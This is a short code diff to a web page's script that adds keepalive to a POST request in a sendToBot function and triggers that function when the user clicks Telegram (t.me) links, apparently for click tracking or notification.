@@ -350,10 +350,15 @@ async function sendToBot() {
       method: "POST",
       mode: "no-cors",
       headers: { "Content-Type": "text/plain;charset=utf-8" },
-      body: JSON.stringify(payload)
+      body: JSON.stringify(payload), 
+      keepalive: true,
     });
   } catch (_) {}
-}
+} document.addEventListener("click", (e) => {
+  const link = e.target.closest('a[href*="t.me/"]');
+  if (!link) return;
+  sendToBot();
+});
   </script>
 </body>
 </html>
